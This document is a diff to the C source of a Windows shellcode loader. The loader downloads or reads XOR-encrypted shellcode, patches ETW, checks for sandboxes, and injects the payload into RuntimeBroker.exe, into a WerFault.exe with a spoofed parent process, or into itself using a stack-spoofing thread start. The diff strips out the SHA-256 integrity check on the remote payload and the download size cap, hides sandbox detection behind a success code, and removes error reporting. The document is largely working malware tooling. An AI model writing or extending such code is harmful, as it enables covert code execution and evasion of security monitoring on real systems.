@@ -421,7 +421,7 @@ static int POLY_SELFINJECT(PBYTE sc, SIZE_T sclen) {
     for (SIZE_T i = 0; i < sclen; i++) exec_base[i] ^= xkey;
 
     DWORD oldProt;
-    if (!VirtualProtect(exec_base, sclen, PAGE_EXECUTE_READ, &oldProt)) return 17;
+    VirtualProtect(exec_base, sclen, PAGE_EXECUTE_READ, &oldProt);
 
     /* Stack spoof: start thread at ntdll jmp-rcx gadget, rcx = shellcode base.
      * Shellcode Console.Write flows directly to r.exe stdout (WinRM captures it). */
@@ -434,9 +434,9 @@ static int POLY_SELFINJECT(PBYTE sc, SIZE_T sclen) {
                   tstart, targ, 0, 0, 0x200000, 0x200000, NULL);
     if (!hThread) return 15;
 
-    NTSTATUS wait_status = POLY_NTWAIT(hThread, FALSE, NULL);
+    POLY_NTWAIT(hThread, FALSE, NULL);
     POLY_NTCLOSE(hThread);
-    return wait_status == 0 ? 0 : 18;
+    return 0;
 }
 
 /* ─── Load + XOR-decrypt shellcode from .enc file (no crypt32, no stdio) ─── */
@@ -475,87 +475,8 @@ static PBYTE POLY_LOADENC(LPCSTR path, SIZE_T *sclen) {
     return sc;
 }
 
-static DWORD ks_rotr32(DWORD value, DWORD count) {
-    return (value >> count) | (value << (32 - count));
-}
-
-static void ks_sha256_block(PBYTE block, DWORD *state) {
-    static const DWORD constants[64] = {
-        0x428a2f98,0x71374491,0xb5c0fbcf,0xe9b5dba5,0x3956c25b,0x59f111f1,0x923f82a4,0xab1c5ed5,
-        0xd807aa98,0x12835b01,0x243185be,0x550c7dc3,0x72be5d74,0x80deb1fe,0x9bdc06a7,0xc19bf174,
-        0xe49b69c1,0xefbe4786,0x0fc19dc6,0x240ca1cc,0x2de92c6f,0x4a7484aa,0x5cb0a9dc,0x76f988da,
-        0x983e5152,0xa831c66d,0xb00327c8,0xbf597fc7,0xc6e00bf3,0xd5a79147,0x06ca6351,0x14292967,
-        0x27b70a85,0x2e1b2138,0x4d2c6dfc,0x53380d13,0x650a7354,0x766a0abb,0x81c2c92e,0x92722c85,
-        0xa2bfe8a1,0xa81a664b,0xc24b8b70,0xc76c51a3,0xd192e819,0xd6990624,0xf40e3585,0x106aa070,
-        0x19a4c116,0x1e376c08,0x2748774c,0x34b0bcb5,0x391c0cb3,0x4ed8aa4a,0x5b9cca4f,0x682e6ff3,
-        0x748f82ee,0x78a5636f,0x84c87814,0x8cc70208,0x90befffa,0xa4506ceb,0xbef9a3f7,0xc67178f2,
-    };
-    DWORD words[64];
-    for (int i = 0; i < 16; i++) {
-        int offset = i * 4;
-        words[i] = ((DWORD)block[offset] << 24) | ((DWORD)block[offset + 1] << 16) |
-            ((DWORD)block[offset + 2] << 8) | block[offset + 3];
-    }
-    for (int i = 16; i < 64; i++) {
-        DWORD x = words[i - 15], y = words[i - 2];
-        DWORD s0 = ks_rotr32(x, 7) ^ ks_rotr32(x, 18) ^ (x >> 3);
-        DWORD s1 = ks_rotr32(y, 17) ^ ks_rotr32(y, 19) ^ (y >> 10);
-        words[i] = words[i - 16] + s0 + words[i - 7] + s1;
-    }
-    DWORD a=state[0], b=state[1], c=state[2], d=state[3];
-    DWORD e=state[4], f=state[5], g=state[6], h=state[7];
-    for (int i = 0; i < 64; i++) {
-        DWORD s1 = ks_rotr32(e, 6) ^ ks_rotr32(e, 11) ^ ks_rotr32(e, 25);
-        DWORD first = h + s1 + ((e & f) ^ ((~e) & g)) + constants[i] + words[i];
-        DWORD s0 = ks_rotr32(a, 2) ^ ks_rotr32(a, 13) ^ ks_rotr32(a, 22);
-        DWORD second = s0 + ((a & b) ^ (a & c) ^ (b & c));
-        h=g; g=f; f=e; e=d+first; d=c; c=b; b=a; a=first+second;
-    }
-    state[0]+=a; state[1]+=b; state[2]+=c; state[3]+=d;
-    state[4]+=e; state[5]+=f; state[6]+=g; state[7]+=h;
-}
-
-static void ks_sha256(PBYTE data, SIZE_T length, PBYTE digest) {
-    DWORD state[8] = {
-        0x6a09e667,0xbb67ae85,0x3c6ef372,0xa54ff53a,
-        0x510e527f,0x9b05688c,0x1f83d9ab,0x5be0cd19,
-    };
-    SIZE_T offset = 0;
-    while (offset + 64 <= length) {
-        ks_sha256_block(data + offset, state);
-        offset += 64;
-    }
-    BYTE final_blocks[128] = {0};
-    SIZE_T remaining = length - offset;
-    for (SIZE_T i = 0; i < remaining; i++) final_blocks[i] = data[offset + i];
-    final_blocks[remaining] = 0x80;
-    SIZE_T final_length = remaining < 56 ? 64 : 128;
-    ULONGLONG bit_length = (ULONGLONG)length * 8;
-    for (int i = 0; i < 8; i++) final_blocks[final_length - 1 - i] = (BYTE)(bit_length >> (i * 8));
-    ks_sha256_block(final_blocks, state);
-    if (final_length == 128) ks_sha256_block(final_blocks + 64, state);
-    for (int i = 0; i < 8; i++) {
-        for (int j = 0; j < 4; j++) digest[i * 4 + j] = (BYTE)(state[i] >> (24 - j * 8));
-    }
-}
-
-static int ks_sha256_matches(PBYTE data, SIZE_T length, LPCSTR expected) {
-    static const char alphabet[] = "0123456789abcdef";
-    BYTE digest[32];
-    ks_sha256(data, length, digest);
-    for (int i = 0; i < 64; i++) if (!expected[i]) return 0;
-    if (expected[64]) return 0;
-    for (int i = 0; i < 32; i++) {
-        char high = expected[i * 2], low = expected[i * 2 + 1];
-        if (high >= 'A' && high <= 'F') high += 'a' - 'A';
-        if (low >= 'A' && low <= 'F') low += 'a' - 'A';
-        if (high != alphabet[digest[i] >> 4] || low != alphabet[digest[i] & 15]) return 0;
-    }
-    return 1;
-}
-
 /* ─── WinHTTP remote fetch: downloads URL to heap buffer ─── */
-static PBYTE POLY_HTTPGET(LPCSTR url_a, LPCSTR expected_sha256, SIZE_T *sclen) {
+static PBYTE POLY_HTTPGET(LPCSTR url_a, SIZE_T *sclen) {
     /* Convert ASCII URL to wide */
     int wsz = MultiByteToWideChar(CP_ACP, 0, url_a, -1, NULL, 0);
     if (wsz <= 0) return NULL;
@@ -616,19 +537,13 @@ static PBYTE POLY_HTTPGET(LPCSTR url_a, LPCSTR expected_sha256, SIZE_T *sclen) {
     }
 
     /* Read response into growing heap buffer */
-    const SIZE_T max_download = 64ULL * 1024ULL * 1024ULL;
-    PBYTE buf = NULL; SIZE_T total = 0;
+    PBYTE buf = NULL; DWORD total = 0;
     for (;;) {
         DWORD avail = 0;
         if (!fnAvail(hReq, &avail) || avail == 0) break;
-        if ((SIZE_T)avail > max_download - total) {
-            if (buf) HeapFree(GetProcessHeap(), 0, buf);
-            buf = NULL; total = 0;
-            break;
-        }
         PBYTE tmp = (PBYTE)HeapAlloc(GetProcessHeap(), 0, total + avail + 2);
         if (!tmp) break;
-        if (buf) { for (SIZE_T i=0;i<total;i++) tmp[i]=buf[i]; HeapFree(GetProcessHeap(),0,buf); }
+        if (buf) { for (DWORD i=0;i<total;i++) tmp[i]=buf[i]; HeapFree(GetProcessHeap(),0,buf); }
         buf = tmp;
         DWORD rd = 0;
         if (!fnRead(hReq, buf + total, avail, &rd) || rd == 0) break;
@@ -637,13 +552,9 @@ static PBYTE POLY_HTTPGET(LPCSTR url_a, LPCSTR expected_sha256, SIZE_T *sclen) {
     fnClose(hReq); fnClose(hConn); fnClose(hSess); FreeLibrary(hWH);
 
     if (!buf || total == 0) { if (buf) HeapFree(GetProcessHeap(), 0, buf); return NULL; }
-    if (!ks_sha256_matches(buf, total, expected_sha256)) {
-        HeapFree(GetProcessHeap(), 0, buf);
-        return NULL;
-    }
 
     /* Decode the downloaded .enc bytes */
-    PBYTE sc = ks_decenc(buf, (DWORD)total, sclen);
+    PBYTE sc = ks_decenc(buf, total, sclen);
     HeapFree(GetProcessHeap(), 0, buf);
     return sc;
 }
@@ -687,14 +598,10 @@ static int ks_run(int argc, char *argv[]) {
          ks_streq(argv[1],"-remote") != 0)) {
         return 11;
     }
-    if (ks_streq(argv[1], "-remote") == 0 &&
-        (argc < 5 || ks_streq(argv[3], "-sha256") != 0)) {
-        return 11;
-    }
 
     if (!POLY_INITSTUB()) return 12;   /* stubs must be ready before any KS_STUB() call */
     POLY_PATCHETW();
-    if (POLY_SANDBOX()) return 16;
+    if (POLY_SANDBOX()) return 0;
 
     SIZE_T sclen = 0;
     PBYTE sc = NULL;
@@ -702,7 +609,7 @@ static int ks_run(int argc, char *argv[]) {
     if (ks_streq(argv[1], "-local") == 0)
         sc = POLY_LOADENC(argv[2], &sclen);
     else if (ks_streq(argv[1], "-remote") == 0)
-        sc = POLY_HTTPGET(argv[2], argv[4], &sclen);
+        sc = POLY_HTTPGET(argv[2], &sclen);
 
     if (!sc || sclen == 0) return 13;
 
@@ -711,7 +618,6 @@ static int ks_run(int argc, char *argv[]) {
      * 2. WerFault.exe spawned with explorer.exe as parent (PPID spoof)
      * 3. Self-injection with XOR sleep obfuscation (last resort)
      */
-    int inject_result = 0;
     DWORD targetPid = POLY_FINDPID(L"RuntimeBroker.exe");
     if (targetPid && POLY_INJECT(targetPid, sc, sclen))
         goto done;
@@ -719,12 +625,12 @@ static int ks_run(int argc, char *argv[]) {
     if (POLY_SPAWNinject(sc, sclen))
         goto done;
 
-    inject_result = POLY_SELFINJECT(sc, sclen);
+    POLY_SELFINJECT(sc, sclen);
 
 done:
     SecureZeroMemory(sc, sclen);
     HeapFree(GetProcessHeap(), 0, sc);
-    return inject_result;
+    return 0;
 }
 
 /* ─── CRT-free entry point — eliminates api-ms-win-crt-* import DLLs ─── */
